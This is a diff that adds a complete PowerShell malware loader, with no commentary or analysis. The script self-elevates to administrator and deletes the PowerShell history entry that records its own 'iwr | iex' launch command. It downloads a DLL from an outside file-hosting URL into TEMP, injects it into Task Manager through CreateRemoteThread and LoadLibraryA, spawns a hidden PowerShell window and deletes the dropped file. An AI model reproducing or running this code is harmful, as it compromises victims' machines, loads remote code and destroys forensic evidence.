@@ -1,0 +1,103 @@
+# === Self-Elevate ===
+if (-NOT ([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole([Security.Principal.WindowsBuiltInRole]::Administrator)) {
+    Start-Process powershell.exe -Verb RunAs -ArgumentList "-NoProfile", "-ExecutionPolicy Bypass", "-File `"$PSCommandPath`""
+    exit
+}
+
+# === Clear PSReadLine History ===
+$psReadLinePaths = @(
+    (Join-Path $env:APPDATA 'Microsoft\Windows\PowerShell\PSReadLine'),
+    (Join-Path $env:APPDATA 'Microsoft\PowerShell\PSReadLine')
+)
+$historyFiles = @()
+foreach ($path in $psReadLinePaths) {
+    if (Test-Path -LiteralPath $path) {
+        $historyFiles += Get-ChildItem -LiteralPath $path -Filter '*_history.txt' -ErrorAction SilentlyContinue | Select-Object -ExpandProperty FullName
+    }
+}
+$historyFiles = $historyFiles | Select-Object -Unique
+try { 
+    $histPath = (Get-PSReadLineOption -ErrorAction SilentlyContinue).HistorySavePath
+    if ($histPath -and $historyFiles -notcontains $histPath) { 
+        $historyFiles = @($histPath) + $historyFiles 
+    }
+} catch { }
+
+foreach ($file in $historyFiles) {
+    if (-not $file -or -not (Test-Path -LiteralPath $file)) { continue }
+    try {
+        $lines = [System.IO.File]::ReadAllLines($file, [System.Text.Encoding]::UTF8)
+        if ($lines.Count -eq 0) { continue }
+        $lastLine = $lines[-1].TrimEnd("`r`n")
+        if ($lastLine -match 'UseBasicParsing' -and ($lastLine -match '\biex\b' -or $lastLine -match 'Invoke-Expression') -and ($lastLine -match '\biwr\b' -or $lastLine -match 'Invoke-WebRequest')) {
+            $newLines = $lines[0..($lines.Count - 2)]
+            $retry = 0
+            while ($retry -lt 8) {
+                try {
+                    [System.IO.File]::WriteAllLines($file, $newLines, [System.Text.UTF8Encoding]::new($false))
+                    break
+                } catch {
+                    if ($retry -lt 7) { Start-Sleep -Milliseconds 300 }
+                    $retry++
+                }
+            }
+        }
+    } catch { }
+}
+
+# === LookupFunc ===
+function LookupFunc {
+    Param ($moduleName, $functionName)
+    $signature = @'
+    [DllImport("kernel32.dll")] public static extern IntPtr GetProcAddress(IntPtr hModule, string procName);
+    [DllImport("kernel32.dll")] public static extern IntPtr GetModuleHandle(string lpModuleName);
+'@
+    $kernel32 = Add-Type -MemberDefinition $signature -Name 'Kernel32' -Namespace 'Win32' -PassThru
+    return $kernel32::GetProcAddress($kernel32::GetModuleHandle($moduleName), $functionName)
+}
+
+function getDelegateType {
+    Param ([Type[]]$func, [Type]$delType = [Void])
+    $type = [AppDomain]::CurrentDomain.DefineDynamicAssembly((New-Object System.Reflection.AssemblyName('ReflectedDelegate')), [System.Reflection.Emit.AssemblyBuilderAccess]::Run).DefineDynamicModule('InMemoryModule', $false).DefineType('MyDelegateType', 'Class, Public, Sealed, AnsiClass, AutoClass', [System.MulticastDelegate])
+    $type.DefineConstructor('RTSpecialName, HideBySig, Public', [System.Reflection.CallingConventions]::Standard, $func).SetImplementationFlags('Runtime, Managed')
+    $type.DefineMethod('Invoke', 'Public, HideBySig, NewSlot, Virtual', $delType, $func).SetImplementationFlags('Runtime, Managed')
+    return $type.CreateType()
+}
+
+# === Download DLL ===
+$dllFileName = "{124F-41A0-9B3C-4D8E}.dll"
+$dllPath = Join-Path $env:TEMP $dllFileName
+$dllUrl = "https://catboxvip.com/upload/files/2026/04/Y5eEG54LwP.dll"
+
+try {
+    (New-Object System.Net.WebClient).DownloadFile($dllUrl, $dllPath)
+} catch {
+    exit 1
+}
+
+# === Target Process: Task Manager ===
+$processName = "taskmgr"
+$proc = Get-Process -Name $processName -ErrorAction SilentlyContinue
+if (-not $proc) {
+    Start-Process (Join-Path "$env:SystemRoot\System32" "taskmgr.exe")
+    Start-Sleep 2
+    $proc = Get-Process -Name $processName
+}
+$pid1 = $proc[0].Id
+
+# === Injection ===
+$hProcess = [System.Runtime.InteropServices.Marshal]::GetDelegateForFunctionPointer((LookupFunc kernel32.dll OpenProcess), (getDelegateType @([UInt32],[UInt32],[Int]) ([IntPtr]))).Invoke(0x001F0FFF, 0, $pid1)
+$addr = [System.Runtime.InteropServices.Marshal]::GetDelegateForFunctionPointer((LookupFunc kernel32.dll VirtualAllocEx), (getDelegateType @([IntPtr],[IntPtr],[UInt32],[UInt32],[UInt32]) ([IntPtr]))).Invoke($hProcess, [IntPtr]::Zero, 0x1000, 0x3000, 0x40)
+[Byte[]]$dllBytes = [Text.Encoding]::ASCII.GetBytes($dllPath + "`0")
+[System.Runtime.InteropServices.Marshal]::GetDelegateForFunctionPointer((LookupFunc kernel32.dll WriteProcessMemory), (getDelegateType @([IntPtr],[IntPtr],[Byte[]],[Int],[IntPtr]) ([Bool]))).Invoke($hProcess, $addr, $dllBytes, $dllBytes.Length, [IntPtr]::Zero) | Out-Null
+$loadLibAddr = LookupFunc kernel32.dll LoadLibraryA
+$hThread = [System.Runtime.InteropServices.Marshal]::GetDelegateForFunctionPointer((LookupFunc kernel32.dll CreateRemoteThread), (getDelegateType @([IntPtr],[IntPtr],[UInt32],[IntPtr],[IntPtr],[UInt32],[IntPtr]) ([IntPtr]))).Invoke($hProcess, [IntPtr]::Zero, 0, $loadLibAddr, $addr, 0, [IntPtr]::Zero)
+
+# === If injection success, open PowerShell ===
+if ($hThread -ne [IntPtr]::Zero) {
+    Start-Process powershell.exe -WindowStyle Hidden
+}
+
+# === Cleanup ===
+Remove-Item $dllPath -Force -ErrorAction SilentlyContinue
+[GC]::Collect()
